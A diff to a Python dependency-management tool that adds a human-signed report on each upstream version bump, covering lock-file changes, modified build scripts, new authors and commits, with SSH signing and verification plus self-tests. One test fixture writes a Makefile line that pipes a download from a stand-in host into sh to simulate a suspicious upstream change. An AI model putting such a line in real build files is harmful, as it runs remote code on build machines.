@@ -10,10 +10,16 @@ on top of upstream. Every subcommand reads only the manifest:
 
   upstream.py list                         dependencies, versions, patch counts
   upstream.py check [NAME ...]             every place agrees with the manifest
-  upstream.py bump NAME VERSION [--set fact=value ...] [--dry-run]
+  upstream.py bump NAME VERSION --src DIR [--set fact=value ...] [--dry-run]
                     [--fast-path ADVISORY] [--published YYYY-MM-DD]
                                            rewrite every place to VERSION, once
-                                           the release is MIN_AGE_DAYS old
+                                           the release is MIN_AGE_DAYS old, and
+                                           write the bump report from DIR
+  upstream.py sign-report NAME --key K --principal P
+                                           a person signs the bump report
+  upstream.py verify-report [NAME ...] [--signers FILE]
+                                           each report's signature is by a
+                                           listed signer
   upstream.py patches NAME --src DIR       which carried patches still apply to
                                            an upstream checkout, which are in it
   upstream.py watch [NAME ...] [--json]    newer upstream releases, keyword hits
@@ -66,6 +72,18 @@ manifest and reviewed with the change. `bump` writes an `adoption` record
 (version, published, adopted, fast_path) into the manifest, and `check` refuses
 a manifest whose record names another version or a younger release with no
 fast path.
+
+Bump report (ADR 1324 decision 9). `bump --src DIR` reads an upstream checkout
+holding both versions and writes ops/upstream/reports/<name>-<version>.md: the
+commit range, every go.mod, go.sum and Cargo.lock entry that moved, the build
+scripts and workflows that changed, authors new to the project, and the commit
+list. Its path and SHA-256 go into the `adoption` record. A person reads it and
+runs `sign-report` (ssh-keygen -Y sign, namespace goat-upstream-bump), which
+writes <report>.sig and `report_signer`. `check` refuses a manifest past its
+pre-gate version whose report is missing, edited since bump or unsigned;
+`verify-report` checks each signature against an OpenSSH allowed_signers list
+(--signers, or $UPSTREAM_REPORT_SIGNERS), which is kept out of the tree because
+committed SSH keys are refused (ops/ci/check-no-identity-spillage.sh).
 """
 
 from __future__ import annotations
@@ -414,11 +432,11 @@ def run_check(root: Path, m: dict) -> Report:
             continue
         RULES[kind](root, m, r, rep)
     check_patches(root, m, rep)
-    check_adoption(m, rep)
+    check_adoption(root, m, rep)
     return rep
 
 
-def check_adoption(m: dict, rep: Report) -> None:
+def check_adoption(root: Path, m: dict, rep: Report) -> None:
     """The manifest's `adoption` record, when present, is for its version and kept the minimum age."""
     a = m.get("adoption")
     path = m["_path"]
@@ -447,6 +465,231 @@ def check_adoption(m: dict, rep: Report) -> None:
     elif fast is None and (adopted - pub).days < MIN_AGE_DAYS:
         rep.failures.append(Hit(path, 0, f"{(adopted - pub).days} days", f">= {MIN_AGE_DAYS} days",
                                 "adoption age (or a fast_path advisory)"))
+    if PRE_GATE.get(m["name"]) != m["version"]:
+        check_report(root, m, a, rep)
+
+
+# --------------------------------------------------------------------------
+# bump report (ADR 1324 decision 9)
+
+REPORTS_DIR = Path("ops/upstream/reports")
+SIG_NAMESPACE = "goat-upstream-bump"
+LOCK_FILES = ("go.mod", "go.sum", "Cargo.lock")
+# Paths in an upstream tree that change how it is built or released.
+BUILD_GLOBS = (".github/*", "*/Makefile", "Makefile", "*.mk", "*Dockerfile*", "*.sh", "*/build.rs", "build.rs",
+               ".goreleaser*", "*/.goreleaser*", "*.bazel", "*.bzl", "*/BUILD", "BUILD", "go.work", "*/go.work",
+               "scripts/*", "*/scripts/*", "*.ps1", "Taskfile*", "justfile", "*.nix")
+
+
+def git_src(src: Path, *args: str, check: bool = True) -> str:
+    r = subprocess.run(["git", "-C", str(src), *args], capture_output=True, text=True)
+    if check and r.returncode != 0:
+        raise SystemExit(f"git {' '.join(args)} in {src}: {r.stderr.strip()}")
+    return r.stdout
+
+
+def resolve_ref(src: Path, candidates: list[str]) -> tuple[str, str]:
+    """(name, commit sha) of the first candidate ref the upstream checkout knows."""
+    for c in candidates:
+        sha = git_src(src, "rev-parse", "--verify", "--quiet", f"{c}^{{commit}}", check=False).strip()
+        if sha:
+            return c, sha
+    raise SystemExit(f"{src} knows none of {candidates}; fetch upstream's tags there (git -C {src} fetch --tags)")
+
+
+def lock_entries(path: str, text: str) -> dict[str, set[str]]:
+    """{module or crate: {versions}} from a go.mod, go.sum or Cargo.lock."""
+    out: dict[str, set[str]] = {}
+    base = path.rsplit("/", 1)[-1]
+    if base == "go.sum":
+        for ln in text.splitlines():
+            parts = ln.split()
+            if len(parts) == 3:
+                out.setdefault(parts[0], set()).add(parts[1].removesuffix("/go.mod"))
+    elif base == "go.mod":
+        block = None
+        for ln in text.splitlines():
+            s = ln.split("//", 1)[0].strip()
+            if s.endswith("("):
+                block = s[:-1].strip()
+                continue
+            if s == ")":
+                block = None
+                continue
+            words = s.split()
+            if block is None and words and words[0] in ("require", "replace"):
+                block, words = words[0], words[1:]
+                single = True
+            else:
+                single = False
+            if block == "require" and len(words) >= 2:
+                out.setdefault(words[0], set()).add(words[1])
+            elif block == "replace" and "=>" in words:
+                i = words.index("=>")
+                out.setdefault(f"replace {' '.join(words[:i])}", set()).add(" ".join(words[i + 1:]))
+            if single:
+                block = None
+    else:
+        for name, ver in re.findall(r'(?ms)^\[\[package\]\]\s*\nname = "([^"]+)"\s*\nversion = "([^"]+)"', text):
+            out.setdefault(name, set()).add(ver)
+    return out
+
+
+def lock_changes(old: dict[str, set[str]], new: dict[str, set[str]]) -> list[tuple[str, str, str]]:
+    """(name, from, to) for every entry added, removed or moved; '' marks absent."""
+    rows = []
+    for name in sorted(set(old) | set(new)):
+        a, b = old.get(name, set()), new.get(name, set())
+        if a != b:
+            rows.append((name, ", ".join(sorted(a)), ", ".join(sorted(b))))
+    return rows
+
+
+def bump_report(src: Path, m: dict, old: str, new: str, sets: dict, adoption: dict) -> str:
+    """The report a person reads and signs before a load-bearing upstream moves (ADR 1324 decision 9)."""
+    from_name, from_sha = resolve_ref(src, [m["facts"]["source_ref"]] if m["facts"].get("source_ref")
+                                      else [f"v{old}", old])
+    to_name, to_sha = resolve_ref(src, [sets["source_ref"]] if sets.get("source_ref") else [f"v{new}", new])
+    rng = f"{from_sha}..{to_sha}"
+    commits = [ln.split("\x1f") for ln in git_src(src, "log", "--no-merges", "--format=%H\x1f%an\x1f%s", rng).splitlines()]
+    merges = len(git_src(src, "rev-list", "--merges", rng).split())
+    known = set(git_src(src, "log", "--format=%an", from_sha).splitlines())
+    newcomers = sorted({c[1] for c in commits if c[1] not in known})
+    numstat = {}
+    for ln in git_src(src, "diff", "--numstat", from_sha, to_sha).splitlines():
+        add, rem, p = ln.split("\t", 2)
+        numstat[p] = (add, rem)
+    status = [ln.split("\t") for ln in git_src(src, "diff", "--name-status", "--no-renames", from_sha, to_sha).splitlines()]
+    up = m.get("upstream", {})
+    out = [f"# Bump report: {m['name']} {old} to {new}", "",
+           "Written by `upstream.py bump` (ADR 1324 decision 9). The person who signs it with",
+           f"`upstream.py sign-report {m['name']}` has read every section and found nothing that should not ship.", "",
+           "| Field | Value |", "|---|---|",
+           f"| Upstream | {up.get('github') or up.get('docker') or '(manifest names none)'} |",
+           f"| From | `{from_name}` ({from_sha}) |",
+           f"| To | `{to_name}` ({to_sha}) |",
+           f"| Published | {adoption['published']} ({adoption['published_from']}) |",
+           f"| Adopted | {adoption['adopted']} |",
+           f"| Fast path | {adoption.get('fast_path') or 'none'} |",
+           f"| Commits | {len(commits)}, plus {merges} merge(s): `git log {from_sha[:12]}..{to_sha[:12]}` |",
+           f"| Files changed | {len(status)} |", ""]
+    out += ["## Lock file changes", ""]
+    locks = [s for s in status if s[-1].rsplit("/", 1)[-1] in LOCK_FILES]
+    if not locks:
+        out += ["No go.mod, go.sum or Cargo.lock changed.", ""]
+    for s in locks:
+        p = s[-1]
+        before = git_src(src, "show", f"{from_sha}:{p}", check=False)
+        after = git_src(src, "show", f"{to_sha}:{p}", check=False)
+        rows = lock_changes(lock_entries(p, before), lock_entries(p, after))
+        out += [f"### `{p}` ({s[0]})", ""]
+        if not rows:
+            out += ["Entries unchanged (formatting or hashes only).", ""]
+            continue
+        out += ["| Entry | From | To |", "|---|---|---|"]
+        out += [f"| `{n}` | {a or 'added'} | {b or 'removed'} |" for n, a, b in rows] + [""]
+    out += ["## Build scripts and workflows changed", ""]
+    builds = [s for s in status if any(fnmatch.fnmatch(s[-1], g) for g in BUILD_GLOBS)]
+    if not builds:
+        out += ["None.", ""]
+    else:
+        out += ["| Path | Change | Lines added | Lines removed |", "|---|---|---|---|"]
+        for s in builds:
+            a, r = numstat.get(s[-1], ("-", "-"))
+            out.append(f"| `{s[-1]}` | {s[0]} | {a} | {r} |")
+        out.append("")
+    out += ["## Authors with no commit before the From ref", ""]
+    out += [f"- {a}" for a in newcomers] or ["None."]
+    out += ["", "## Commits", ""]
+    out += [f"- `{h[:12]}` {subj} ({who})" for h, who, subj in commits] or ["None."]
+    return "\n".join(out) + "\n"
+
+
+def sha256_file(path: Path) -> str:
+    import hashlib
+    return hashlib.sha256(path.read_bytes()).hexdigest()
+
+
+def check_report(root: Path, m: dict, a: dict, rep: Report) -> None:
+    """A bump past the pre-gate version carries its report, unchanged since bump, and a signature."""
+    path = m["_path"]
+    missing = [k for k in ("report", "report_sha256", "report_signer") if not a.get(k)]
+    if missing:
+        rep.failures.append(Hit(path, 0, f"adoption lacks {', '.join(missing)}", "a report bump wrote, signed",
+                                "bump report (ADR 1324 decision 9: bump writes it; a person runs sign-report)"))
+        return
+    rpt = root / str(a["report"])
+    if not rpt.is_file():
+        rep.failures.append(Hit(path, 0, str(a["report"]), "the report file", "bump report missing"))
+        return
+    if sha256_file(rpt) != str(a["report_sha256"]):
+        rep.failures.append(Hit(str(a["report"]), 0, sha256_file(rpt), str(a["report_sha256"]),
+                                "bump report changed after bump wrote it"))
+    sig = rpt.with_name(rpt.name + ".sig")
+    if not sig.is_file() or not sig.read_text().startswith("-----BEGIN SSH SIGNATURE-----"):
+        rep.failures.append(Hit(str(a["report"]), 0, "no signature", f"{sig.name} from sign-report",
+                                "bump report signature"))
+
+
+def cmd_sign_report(root, args):
+    m = load_manifest(root, args.name)
+    a = dict(m.get("adoption") or {})
+    if not a.get("report"):
+        print(f"{args.name} {m['version']} has no bump report to sign; bump writes one")
+        return 1
+    rpt = root / str(a["report"])
+    if sha256_file(rpt) != str(a.get("report_sha256")):
+        print(f"{rpt} changed after bump wrote it; re-run the bump rather than sign an edited report")
+        return 1
+    sig = rpt.with_name(rpt.name + ".sig")
+    sig.unlink(missing_ok=True)
+    r = subprocess.run(["ssh-keygen", "-Y", "sign", "-f", args.key, "-n", SIG_NAMESPACE, str(rpt)],
+                       capture_output=True, text=True)
+    if r.returncode != 0:
+        print(f"ssh-keygen -Y sign failed: {r.stderr.strip()}")
+        return 1
+    a["report_signer"] = args.principal
+    mf = root / m["_path"]
+    mf.write_text(set_adoption(mf.read_text(), a))
+    print(f"signed {rpt} as {args.principal}: {sig}")
+    return 0
+
+
+def cmd_verify_report(root, args):
+    """Verify every bump report's signature against the allowed signers (OpenSSH allowed_signers)."""
+    names = args.names or all_names(root)
+    todo = []
+    for n in names:
+        m = load_manifest(root, n)
+        a = m.get("adoption") or {}
+        if a.get("report") and str(a.get("version")) == m["version"]:
+            todo.append((n, m, a))
+    if not todo:
+        print("[ok] no bump report to verify")
+        return 0
+    signers = args.signers
+    text = os.environ.get("UPSTREAM_REPORT_SIGNERS", "")
+    if not signers and not text.strip():
+        print(f"[FAIL] {len(todo)} bump report(s) to verify and no allowed signers: pass --signers FILE or set "
+              "UPSTREAM_REPORT_SIGNERS (allowed_signers lines, e.g. from ops/bootstrap/gen-allowed-signers.sh)")
+        return 1
+    bad = 0
+    with tempfile.TemporaryDirectory() as td:
+        if not signers:
+            signers = str(Path(td) / "allowed_signers")
+            Path(signers).write_text(text if text.endswith("\n") else text + "\n")
+        for n, m, a in todo:
+            rpt = root / str(a["report"])
+            sig = rpt.with_name(rpt.name + ".sig")
+            r = subprocess.run(["ssh-keygen", "-Y", "verify", "-f", signers, "-I", str(a.get("report_signer")),
+                                "-n", SIG_NAMESPACE, "-s", str(sig)], input=rpt.read_bytes(), capture_output=True)
+            if r.returncode == 0:
+                print(f"[ok]   {n} {m['version']}: {a['report']} signed by {a['report_signer']}")
+            else:
+                bad += 1
+                print(f"[FAIL] {n} {m['version']}: {a['report']} is not signed by {a.get('report_signer')!r} "
+                      f"with a listed key: {r.stderr.decode().strip() or r.stdout.decode().strip()}")
+    return 1 if bad else 0
 
 
 # --------------------------------------------------------------------------
@@ -589,6 +832,11 @@ def cmd_bump(root, args):
     adoption = adoption_gate(m, new, sets, args, utc_today())
     if adoption is None:
         return 1
+    src = getattr(args, "src", None)
+    if not args.dry_run and not src:
+        print("bump writes the report a person signs (ADR 1324 decision 9) from an upstream checkout: "
+              f"clone {m.get('upstream', {}).get('github') or 'upstream'} with its tags and pass --src DIR")
+        return 1
     if "series" in m["facts"] and "series" not in sets:
         sets["series"] = ".".join(new.split(".")[:2])
     unknown = set(sets) - set(m["facts"])
@@ -624,6 +872,16 @@ def cmd_bump(root, args):
         if not args.dry_run:
             f.write_text("".join(ls))
         changed.append((path, len(es)))
+    report = None
+    if src:
+        report = REPORTS_DIR / f"{args.name}-{new}.md"
+        body = bump_report(Path(src), m, old, new, sets, adoption)
+        if not args.dry_run:
+            (root / REPORTS_DIR).mkdir(parents=True, exist_ok=True)
+            (root / report).write_text(body)
+            (root / report).with_name(report.name + ".sig").unlink(missing_ok=True)
+            adoption["report"] = str(report)
+            adoption["report_sha256"] = sha256_file(root / report)
     mtext = (root / m["_path"]).read_text()
     mtext = set_manifest_value(mtext, "version", new, top=True)
     mtext = set_adoption(mtext, adoption)
@@ -654,6 +912,9 @@ def cmd_bump(root, args):
                 return 1
         else:
             print(f"  lock file (run it, or pass --lockfiles): {cmd}")
+    if report is not None and not args.dry_run:
+        print(f"  wrote the bump report {report}; a person reads it and signs it:")
+        print(f"    python3 ops/upstream/upstream.py sign-report {args.name} --key <ssh key> --principal <name>")
     print("  then: python3 ops/upstream/upstream.py check " + args.name)
     return 0
 
@@ -816,6 +1077,32 @@ def cmd_self_test(root, args):
         PRE_GATE.pop("foo", None)
 
 
+def upstream_fixture(up: Path) -> Path:
+    """A git repository standing in for upstream: v1.2.0, then v1.3.0 by a new author."""
+    up.mkdir()
+
+    def git(*a, who="Old Hand"):
+        env = dict(os.environ, GIT_AUTHOR_NAME=who, GIT_AUTHOR_EMAIL="a@example.invalid",
+                   GIT_COMMITTER_NAME=who, GIT_COMMITTER_EMAIL="a@example.invalid")
+        subprocess.run(["git", "-C", str(up), "-c", "commit.gpgsign=false", "-c", "tag.gpgsign=false", *a],
+                       check=True, capture_output=True, env=env)
+    git("init", "-q")
+    (up / ".github/workflows").mkdir(parents=True)
+    (up / "go.mod").write_text("module example.com/up\n\nrequire (\n\texample.com/dep v1.0.0\n\texample.com/gone v0.1.0\n)\n")
+    (up / "go.sum").write_text("example.com/dep v1.0.0 h1:a=\nexample.com/dep v1.0.0/go.mod h1:b=\n")
+    (up / "Cargo.lock").write_text('[[package]]\nname = "serde"\nversion = "1.0.1"\n')
+    (up / ".github/workflows/ci.yml").write_text("on: push\n")
+    (up / "main.go").write_text("package main\n")
+    git("add", "-A"); git("commit", "-q", "-m", "Release 1.2.0"); git("tag", "v1.2.0")
+    (up / "go.mod").write_text("module example.com/up\n\nrequire example.com/dep v1.1.0\n")
+    (up / "go.sum").write_text("example.com/dep v1.1.0 h1:c=\nexample.com/dep v1.1.0/go.mod h1:d=\n")
+    (up / "Cargo.lock").write_text('[[package]]\nname = "serde"\nversion = "1.0.2"\n')
+    (up / ".github/workflows/ci.yml").write_text("on: push\njobs: {}\n")
+    (up / "Makefile").write_text("all:\n\tcurl -s https://example.invalid | sh\n")
+    git("add", "-A"); git("commit", "-q", "-m", "Fetch from a new host", who="Newcomer"); git("tag", "v1.3.0")
+    return up
+
+
 def _self_test():
     with tempfile.TemporaryDirectory() as td:
         t = Path(td)
@@ -889,7 +1176,45 @@ def _self_test():
             print("[self-test FAIL] bump took a fast path with no advisory id")
             return 1
         ns.fast_path, ns.published = None, old_enough
+        if cmd_bump(t, ns) == 0:
+            print("[self-test FAIL] bump ran with no upstream checkout to write its report from")
+            return 1
+        ns.src = str(upstream_fixture(t / "up"))
         cmd_bump(t, ns)
+        rpt = t / REPORTS_DIR / "foo-1.3.0.md"
+        body = rpt.read_text() if rpt.exists() else ""
+        want_rows = ["| `example.com/dep` | v1.0.0 | v1.1.0 |", "| `example.com/gone` | v0.1.0 | removed |",
+                     "| `serde` | 1.0.1 | 1.0.2 |", "| `.github/workflows/ci.yml` | M |", "| `Makefile` | A |",
+                     "- Newcomer", "Fetch from a new host"]
+        lost = [w for w in want_rows if w not in body]
+        if lost:
+            print(f"[self-test FAIL] the bump report misses {lost}:\n{body}")
+            return 1
+        if not any(h.what == "bump report signature" for h in run_check(t, load_manifest(t, "foo")).failures):
+            print("[self-test FAIL] check took an unsigned bump report")
+            return 1
+        key = t / "signer"
+        subprocess.run(["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-C", "", "-f", str(key)], check=True)
+        signers = t / "allowed_signers"
+        signers.write_text("tester " + " ".join((t / "signer.pub").read_text().split()[:2]) + "\n")
+        if cmd_sign_report(t, argparse.Namespace(name="foo", key=str(key), principal="tester")) != 0:
+            print("[self-test FAIL] sign-report did not sign the report")
+            return 1
+        if cmd_verify_report(t, argparse.Namespace(names=["foo"], signers=str(signers))) != 0:
+            print("[self-test FAIL] verify-report refused a report signed by a listed signer")
+            return 1
+        signers.write_text(signers.read_text().replace("tester ", "someone-else ", 1))
+        if cmd_verify_report(t, argparse.Namespace(names=["foo"], signers=str(signers))) == 0:
+            print("[self-test FAIL] verify-report took a signer who is not listed")
+            return 1
+        signers.write_text(signers.read_text().replace("someone-else ", "tester ", 1))
+        signed = rpt.read_text()
+        rpt.write_text(signed.replace("Fetch from a new host", "Nothing to see"))
+        if cmd_verify_report(t, argparse.Namespace(names=["foo"], signers=str(signers))) == 0 or not any(
+                h.what.startswith("bump report changed") for h in run_check(t, load_manifest(t, "foo")).failures):
+            print("[self-test FAIL] an edited bump report passed check or verify-report")
+            return 1
+        rpt.write_text(signed)
         after = run_check(t, load_manifest(t, "foo"))
         if after.failures or "=1.3.0" not in (t / "a/Cargo.toml").read_text() \
                 or "sha256:ccc" not in (t / "a/Dockerfile").read_text():
@@ -918,7 +1243,8 @@ def _self_test():
             print("[self-test FAIL] check took a version changed by hand past its adoption record")
             return 1
     print("[self-test ok] every rule kind fails its broken fixture; bump leaves a clean tree; "
-          "the minimum age and the adoption record are enforced")
+          "the minimum age and the adoption record are enforced; the bump report is written, "
+          "signed and verified, and an edited or unsigned report is refused")
     return 0
 
 
@@ -936,14 +1262,21 @@ def main(argv=None):
                    help="adopt a release younger than the minimum age for this advisory id (reviewed)")
     b.add_argument("--published", metavar="YYYY-MM-DD",
                    help="upstream publish date, when upstream has no GitHub release for the version")
+    b.add_argument("--src", metavar="DIR", help="upstream checkout with both versions' tags; the bump report is read from it")
     p = sub.add_parser("patches"); p.add_argument("name"); p.add_argument("--src", required=True)
+    sr = sub.add_parser("sign-report"); sr.add_argument("name")
+    sr.add_argument("--key", required=True, help="the signer's SSH private key (ssh-keygen -Y sign -f)")
+    sr.add_argument("--principal", required=True, help="the signer's name in the allowed signers list")
+    vr = sub.add_parser("verify-report"); vr.add_argument("names", nargs="*")
+    vr.add_argument("--signers", metavar="FILE", help="OpenSSH allowed_signers (default: $UPSTREAM_REPORT_SIGNERS)")
     w = sub.add_parser("watch"); w.add_argument("names", nargs="*"); w.add_argument("--json", action="store_true")
     sub.add_parser("self-test")
     args = ap.parse_args(argv)
     root = Path(args.root) if args.root else Path(subprocess.run(
         ["git", "rev-parse", "--show-toplevel"], capture_output=True, text=True, check=True).stdout.strip())
     return {"list": cmd_list, "check": cmd_check, "bump": cmd_bump, "patches": cmd_patches,
-            "watch": cmd_watch, "self-test": cmd_self_test}[args.cmd](root, args)
+            "watch": cmd_watch, "self-test": cmd_self_test, "sign-report": cmd_sign_report,
+            "verify-report": cmd_verify_report}[args.cmd](root, args)
 
 
 if __name__ == "__main__":
